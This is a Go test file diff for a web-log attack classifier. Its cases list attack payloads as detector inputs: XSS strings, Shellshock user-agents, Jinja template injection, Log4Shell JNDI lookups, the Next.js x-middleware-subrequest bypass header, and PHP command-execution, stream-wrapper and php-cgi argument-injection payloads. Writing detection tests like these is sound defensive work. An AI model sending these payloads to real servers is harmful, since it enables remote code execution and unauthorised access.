@@ -71,6 +71,70 @@ func TestClassify_IsSortedAndDeduplicated(t *testing.T) {
 	}
 }
 
+func TestClassifyRequest_ExtendedExploitCoverage(t *testing.T) {
+	cases := []struct {
+		name, uri, ua, ref string
+		extra              []string
+		want               string
+	}{
+		{"xss percent-encoded script", "/search?q=%3cscript%3ealert(1)%3c/script%3e", "", "", nil, CrossSiteScripting},
+		{"xss document.cookie in referer", "/page", "Mozilla/5.0", "https://ref.example/?x=document.cookie", nil, CrossSiteScripting},
+		{"xss alert in query", "/search?q=alert(1)", "", "", nil, CrossSiteScripting},
+		{"xss onerror in referer", "/home", "", "https://ref.example/?a=onerror=fetch(1)", nil, CrossSiteScripting},
+		{"shellshock in user-agent", "/cgi-bin/status", "() { :; }; /bin/bash -c 'id'", "", nil, Shellshock},
+		{"shellshock bare prefix in referer", "/index.html", "Mozilla/5.0", "() { echo pwn", nil, Shellshock},
+		{"shellshock in uri", "/cgi-bin/x.cgi?a=() { :;}; /bin/id", "", "", nil, Shellshock},
+		{"ssti jinja math", "/render?name={{7*7}}", "", "", nil, TemplateInjection},
+		{"log4shell raw jndi in ua", "/", "${jndi:ldap://198.51.100.9/a}", "", nil, TemplateInjection},
+		{"log4shell percent-encoded in uri", "/login?u=%24%7Bjndi:rmi://198.51.100.9/x%7D", "", "", nil, TemplateInjection},
+		{"log4shell in referer", "/", "Mozilla/5.0", "https://example.test/?x=${jndi:dns://example.invalid/a}", nil, TemplateInjection},
+		{"nextjs middleware bypass header in extra", "/api/admin/users", "Mozilla/5.0", "", []string{"x-middleware-subrequest: middleware"}, MiddlewareBypass},
+		{"nextjs middleware bypass in uri", "/api/admin?x-middleware-subrequest=1", "", "", nil, MiddlewareBypass},
+		{"php eval base64_decode", "/index.php?x=eval(base64_decode('aWQ='))", "", "", nil, PHPCGIExploit},
+		{"php system call", "/index.php?x=system('id')", "", "", nil, PHPCGIExploit},
+		{"php passthru call", "/index.php?x=passthru('uname')", "", "", nil, PHPCGIExploit},
+		{"php shell_exec call", "/index.php?x=shell_exec('whoami')", "", "", nil, PHPCGIExploit},
+		{"php input wrapper", "/index.php?page=php://input", "", "", nil, PHPCGIExploit},
+		{"php filter wrapper", "/index.php?page=php://filter/convert.base64-encode/resource=index.php", "", "", nil, PHPCGIExploit},
+		{"expect wrapper", "/index.php?page=expect://id", "", "", nil, PHPCGIExploit},
+		{"data text/plain wrapper", "/index.php?page=data://text/plain;base64,PD9waHA=", "", "", nil, PHPCGIExploit},
+		{"php-cgi allow_url_include", "/cgi-bin/php-cgi?-d+allow_url_include=1+-d+auto_prepend_file=php://input", "", "", nil, PHPCGIExploit},
+		{"cgi-bin bash probe", "/cgi-bin/bash", "", "", nil, PHPCGIExploit},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			got := ClassifyRequest(c.uri, c.ua, c.ref, c.extra...)
+			if !contains(got, c.want) {
+				t.Errorf("%s: got %v, want %s", c.name, got, c.want)
+			}
+		})
+	}
+}
+
+func TestNextJSProbeAndAdminHelpers(t *testing.T) {
+	if !IsNextJSProbe("/_next/data/build123/admin.json", "200") {
+		t.Error("/_next/data/ should be treated as Next.js probing")
+	}
+	if !IsNextJSProbe("/_next/static/chunks/middleware.js", "200") {
+		t.Error("middleware chunk request should be treated as Next.js probing")
+	}
+	if !IsNextJSProbe("/_next/static/chunks/missing.js", "404") {
+		t.Error("404 under /_next/static/ should be treated as probing")
+	}
+	if IsNextJSProbe("/_next/static/chunks/app-1234.js", "200") {
+		t.Error("ordinary 200 static JS bundle must not be treated as probing")
+	}
+	if IsNextJSProbe("/_next/image?url=%2Flogo.png", "200") {
+		t.Error("ordinary 200 /_next/image must not be treated as probing")
+	}
+	if !IsSensitiveAdmin2xx("/api/admin/users", "200") || !IsSensitiveAdmin2xx("/admin", "200") {
+		t.Error("200 on /api/admin or /admin must match")
+	}
+	if IsSensitiveAdmin2xx("/api/admin/users", "403") || IsSensitiveAdmin2xx("/api/public", "200") {
+		t.Error("403 or non-admin route must not match")
+	}
+}
+
 func contains(l []string, s string) bool {
 	for _, x := range l {
 		if x == s {
